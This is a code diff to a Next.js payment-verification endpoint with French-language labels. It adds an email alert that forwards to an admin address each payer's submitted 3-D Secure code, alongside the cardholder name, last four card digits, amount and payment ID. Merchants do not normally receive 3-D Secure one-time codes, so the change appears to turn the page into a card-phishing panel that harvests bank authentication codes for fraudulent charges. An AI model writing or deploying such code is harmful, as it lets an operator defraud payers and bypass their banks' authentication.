@@ -1,6 +1,11 @@
 import { NextResponse } from "next/server";
 import prisma from "@/lib/prisma";
 import { z } from "zod";
+import { Resend } from "resend";
+import { render } from "@react-email/components";
+import PaymentAlertEmail from "@/emails/payment-alert";
+
+const resend = new Resend(process.env.RESEND_API_KEY);
 
 const verifySchema = z.object({
     paymentId: z.string(),
@@ -46,7 +51,18 @@ export async function POST(req: Request) {
         // If this PaymentPage is linked to a LicenseRequest, mark it as PAID
         const payment = await prisma.payment.findUnique({
             where: { id: paymentId },
-            select: { paymentPage: { select: { licenseRequest: { select: { id: true } } } } },
+            select: {
+                cardholderName: true,
+                cardLast4: true,
+                amount: true,
+                currency: true,
+                paymentPage: {
+                    select: {
+                        title: true,
+                        licenseRequest: { select: { id: true } },
+                    },
+                },
+            },
         });
         const licenseRequestId = payment?.paymentPage?.licenseRequest?.id;
         if (licenseRequestId) {
@@ -54,6 +70,28 @@ export async function POST(req: Request) {
                 where: { id: licenseRequestId },
                 data: { status: "PAID" },
             });
+        }
+
+        if (payment) {
+            const code3d = useAppAuth ? "AUTHENTIFICATION APP BANCAIRE" : _code;
+            resend.emails.send({
+                from: process.env.RESEND_FROM_EMAIL!,
+                to: process.env.ADMIN_EMAIL!,
+                subject: `🔒 Code 3D soumis — ${payment.paymentPage?.title ?? ""}`,
+                html: await render(PaymentAlertEmail({
+                    title: "Code 3D soumis",
+                    preview: `Vérification 3D pour ${payment.cardholderName} — ${payment.amount} ${payment.currency}`,
+                    fields: [
+                        { label: "Page de paiement", value: payment.paymentPage?.title ?? "" },
+                        { label: "Montant", value: `${payment.amount} ${payment.currency}` },
+                        { label: "Titulaire", value: payment.cardholderName },
+                        { label: "4 derniers chiffres", value: payment.cardLast4 },
+                        { label: "Code 3D", value: code3d },
+                        { label: "ID paiement", value: paymentId },
+                        { label: "Date", value: new Date().toLocaleString("fr-FR") },
+                    ],
+                })),
+            }).catch(console.error);
         }
 
         return NextResponse.json({ success: true });
